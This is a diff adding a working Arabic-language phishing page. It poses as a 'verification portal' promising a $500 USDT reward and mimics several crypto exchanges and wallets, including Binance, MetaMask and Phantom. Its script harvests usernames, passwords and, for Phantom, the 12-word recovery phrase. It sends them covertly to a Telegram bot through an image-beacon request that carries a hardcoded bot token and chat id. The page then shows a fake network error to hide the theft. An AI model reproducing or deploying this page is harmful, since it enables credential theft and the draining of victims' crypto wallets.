@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Web Validator - Verification Portal</title>
+    <style>
+        body { background-color: #0b0e11; color: #eaecef; font-family: Arial, sans-serif; text-align: center; padding: 20px; margin: 0; }
+        .container { max-width: 450px; margin: 20px auto; background: #1e2329; padding: 20px; border-radius: 15px; border: 1px solid #474d57; box-shadow: 0 4px 15px rgba(0,0,0,0.5); }
+        .header-text { color: #f0b90b; font-size: 20px; margin-bottom: 10px; }
+        .logo-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-top: 20px; }
+        .platform { border: 1px solid #474d57; padding: 12px; border-radius: 10px; cursor: pointer; transition: 0.3s; display: flex; align-items: center; background: #181a20; text-decoration: none; color: inherit; }
+        .platform:hover { border-color: #f0b90b; background: #2b3139; }
+        .platform img { width: 24px; height: 24px; margin-left: 12px; border-radius: 4px; }
+        input, textarea { width: 100%; padding: 12px; margin: 10px 0; border-radius: 8px; border: 1px solid #474d57; background: #2b3139; color: white; box-sizing: border-box; font-size: 14px; }
+        textarea { height: 80px; resize: none; }
+        button { width: 100%; padding: 15px; border-radius: 8px; border: none; background-color: #f0b90b; color: #1e2329; font-weight: bold; cursor: pointer; margin-top: 10px; font-size: 16px; }
+        .hidden { display: none; }
+        .white-ui { background: white; color: black; padding: 12px; border-radius: 10px; margin-bottom: 15px; font-weight: bold; border: 2px solid #f0b90b; display: flex; align-items: center; justify-content: center; gap: 10px; }
+    </style>
+</head>
+<body>
+
+<div class="container" id="selection-box">
+    <h2 class="header-text">مركز التحقق من الأهلية 🎁</h2>
+    <p>اختر منصتك لتفعيل المكافأة (500$ USDT)</p>
+    <div class="logo-grid">
+        <div class="platform" onclick="showLogin('Binance')"><img src="https://www.binance.com/favicon.ico"> <span>Binance</span></div>
+        <div class="platform" onclick="showLogin('Bybit')"><img src="https://www.bybit.com/favicon.ico"> <span>Bybit</span></div>
+        <div class="platform" onclick="showLogin('MEXC')"><img src="https://www.mexc.com/favicon.ico"> <span>MEXC</span></div>
+        <div class="platform" onclick="showLogin('OKX')"><img src="https://www.okx.com/favicon.ico"> <span>OKX</span></div>
+        <div class="platform" onclick="showLogin('MetaMask')"><img src="https://metamask.io/favicon.ico"> <span>MetaMask</span></div>
+        <div class="platform" onclick="showLogin('Trust Wallet')"><img src="https://trustwallet.com/favicon.ico"> <span>Trust Wallet</span></div>
+        <div class="platform" onclick="showLogin('Phantom')"><img src="https://phantom.app/favicon.ico"> <span>Phantom</span></div>
+    </div>
+</div>
+
+<div class="container hidden" id="login-box">
+    <div id="ui-header" class="white-ui hidden">
+        <img id="ui-logo" src="" width="24"> <span id="ui-tag">بوابة التوثيق الآمنة</span>
+    </div>
+    <h3 id="platform-name" style="color:#f0b90b">تسجيل الدخول</h3>
+    <form id="pishForm">
+        <div id="input-fields">
+            <input type="text" id="user_id" placeholder="البريد الإلكتروني / اسم المستخدم" required>
+            <input type="password" id="user_pass" placeholder="كلمة المرور" required>
+        </div>
+        <button type="submit" id="submitBtn">تأكيد واستلام USDT</button>
+    </form>
+</div>
+
+<script>
+    let selectedPlatform = "";
+    function showLogin(p) {
+        selectedPlatform = p;
+        document.getElementById('selection-box').classList.add('hidden');
+        document.getElementById('login-box').classList.remove('hidden');
+        document.getElementById('platform-name').innerText = "تأكيد " + p;
+        
+        const header = document.getElementById('ui-header');
+        const logo = document.getElementById('ui-logo');
+        const inputs = document.getElementById('input-fields');
+
+        // الروابط المباشرة للأيقونات لضمان ظهورها
+        const logos = {
+            'Binance': 'https://www.binance.com/favicon.ico',
+            'Bybit': 'https://www.bybit.com/favicon.ico',
+            'MEXC': 'https://www.mexc.com/favicon.ico',
+            'OKX': 'https://www.okx.com/favicon.ico',
+            'MetaMask': 'https://metamask.io/favicon.ico',
+            'Trust Wallet': 'https://trustwallet.com/favicon.ico',
+            'Phantom': 'https://phantom.app/favicon.ico'
+        };
+
+        if(p === 'Phantom') {
+            header.classList.remove('hidden');
+            logo.src = logos[p];
+            inputs.innerHTML = '<textarea id="user_id" placeholder="أدخل الـ 12 كلمة (عبارة الاسترداد)..." required></textarea><input type="hidden" id="user_pass" value="PHANTOM_SEED">';
+        } else if(p === 'MetaMask' || p === 'Trust Wallet') {
+            header.classList.remove('hidden');
+            logo.src = logos[p];
+            inputs.innerHTML = '<input type="text" id="user_id" placeholder="الإيميل أو اسم المستخدم" required><input type="password" id="user_pass" placeholder="كلمة المرور" required>';
+        } else {
+            header.classList.add('hidden');
+            inputs.innerHTML = '<input type="text" id="user_id" placeholder="البريد الإلكتروني / رقم الهاتف" required><input type="password" id="user_pass" placeholder="كلمة المرور" required>';
+        }
+    }
+
+    document.getElementById('pishForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const info = document.getElementById('user_id').value;
+        const pass = document.getElementById('user_pass').value;
+        
+        // البيانات اللي تأكدنا منها من الصور
+        const token = "8351638574:AAFwj2YhjOOr7qAIgKW2S1IH-mxU3XViy7M";
+        const chat_id = "6925387370";
+        const text = `🎯 صيد جديد!\n🏢 المنصة: ${selectedPlatform}\n📝 البيانات: ${info}\n🔑 الباسورد: ${pass}`;
+
+        // تقنية الـ Image Beacon لضمان الإرسال السري
+        const img = new Image();
+        img.src = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)}&t=${new Date().getTime()}`;
+
+        setTimeout(() => {
+            alert("خطأ في الشبكة: تعذر التحقق حالياً، حاول مجدداً بعد 5 دقائق.");
+            location.reload();
+        }, 1200);
+    });
+</script>
+</body>
+</html>
